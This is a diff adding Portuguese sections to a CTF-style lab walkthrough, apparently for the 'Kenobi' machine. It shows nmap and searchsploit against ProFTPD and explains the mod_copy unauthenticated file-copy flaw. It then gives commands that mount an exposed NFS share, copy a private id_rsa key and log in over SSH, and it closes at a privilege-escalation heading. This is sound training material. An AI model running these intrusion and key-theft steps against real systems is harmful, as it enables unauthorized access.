@@ -59,3 +59,36 @@ PORT    STATE SERVICE
 | nfs-showmount:
 |_ /var * 
 ```
+### Task 3: Ganhando acesso inicial com ProFTPD
+
+Usando o comando:
+```bash
+nmap -p 21 -sV 10.64.169.119
+```
+Temos a versão do ProFTPD usado na porta 21 (FTP Padrão) e,
+usando o comando:
+
+```bash
+searchsploit ProFTPD x.x.x (versão do ProFTPD)
+```
+Temos a quantidade de exploits.`searchsploit` é uma ferramenta de busca de vulnerabilidade direto do site exploit-db.com.
+
+O módulo mod_copy implementa os comandos **SITE CPFR** e **SITE CPTO**, que podem ser usados para copiar arquivos/diretórios de um local para outro no servidor. Qualquer cliente não autenticado pode utilizar esses comando para copiar arquivos de qualquer parte do sistema de arquivos para um destino escolhido.
+
+Montando o diretório /var/tmp na nossa máquina:
+```bash
+mkdir /mnt/kenobiNFS
+mount 10.64.169.119:/var /mnt/kenobiNFS
+ls -la /mnt/kenobiNFS
+```
+Agora temos uma montagem de rede na nossa máquina. Podemos acessar /var/tmp, obter a chave privada `id_rsa` e, em seguida, fazer login na conta do Kenobi.
+
+```bash
+cp /mnt/kenobiNFS/tmp/id_rsa .
+sudo chmod 600 id_rsa
+ssh -i id_rsa kenobi@10.64.169.119
+```
+
+Conectando com o usuário Kenobi pelo ssh. Achando a user flag.
+
+### Task 4: Escalação de privilégios por meio da manipulação de variáveis de caminho
